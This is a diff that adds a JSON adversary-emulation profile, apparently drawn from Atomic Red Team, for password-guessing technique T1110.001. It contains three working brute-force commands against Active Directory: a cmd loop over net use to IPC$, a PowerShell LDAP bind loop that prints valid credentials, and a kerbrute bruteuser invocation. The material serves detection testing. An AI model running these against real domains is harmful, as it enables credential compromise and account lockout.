@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1110_001",
+  "name": "T1110.001: Brute Force: Password Guessing",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1110.001.",
+  "technique_ids": [
+    "T1110.001"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1110.001",
+      "technique_name": "Brute Force: Password Guessing",
+      "name": "Brute Force Credentials of single Active Directory domain users via SMB",
+      "auto_generated_guid": "09480053-2f98-4854-be6e-71ae5f672224",
+      "executor": "command_prompt",
+      "command": "echo Password1> passwords.txt\necho 1q2w3e4r>> passwords.txt\necho Password!>> passwords.txt\necho Spring2022>> passwords.txt\necho ChangeMe!>> passwords.txt\n@FOR /F \"delims=\" %p in (passwords.txt) DO @net use %logonserver%\\IPC$ /user:\"%userdomain%\\#{user}\" \"%p\" 1>NUL 2>&1 && @echo [*] #{user}:%p && @net use /delete %logonserver%\\IPC$ > NUL\n"
+    },
+    {
+      "technique_id": "T1110.001",
+      "technique_name": "Brute Force: Password Guessing",
+      "name": "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)",
+      "auto_generated_guid": "c2969434-672b-4ec8-8df0-bbb91f40e250",
+      "executor": "powershell",
+      "command": "if (\"#{auth}\".ToLower() -NotIn @(\"ntlm\",\"kerberos\")) {\n  Write-Host \"Only 'NTLM' and 'Kerberos' auth methods are supported\"\n  exit 1\n}\n\n[System.Reflection.Assembly]::LoadWithPartialName(\"System.DirectoryServices.Protocols\") | Out-Null\n$di = new-object System.DirectoryServices.Protocols.LdapDirectoryIdentifier(\"#{domain}\",389)\n\n$passwordList = Get-Content -Path \"#{passwords_path}\"\nforeach ($password in $passwordList){\n  $credz = new-object System.Net.NetworkCredential(\"#{user}\", $password, \"#{domain}\")\n  $conn = new-object System.DirectoryServices.Protocols.LdapConnection($di, $credz, [System.DirectoryServices.Protocols.AuthType]::#{auth})\n  try {\n    Write-Host \" [-] Attempting ${password} on account #{user}.\"\n    $conn.bind()\n    # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success\n    Write-Host \" [!] #{user}:${password} are valid credentials!\"\n  } catch {\n    Write-Host $_.Exception.Message\n  }\n}\nWrite-Host \"End of bruteforce\"\n"
+    },
+    {
+      "technique_id": "T1110.001",
+      "technique_name": "Brute Force: Password Guessing",
+      "name": "Password Brute User using Kerbrute Tool",
+      "auto_generated_guid": "59dbeb1a-79a7-4c2a-baf4-46d0f4c761c4",
+      "executor": "powershell",
+      "command": "cd \"PathToAtomicsFolder\\..\\ExternalPayloads\"\n.\\kerbrute.exe bruteuser --dc #{domaincontroller} -d #{domain} $env:temp\\bruteuser.txt TestUser1 \n"
+    }
+  ]
+}
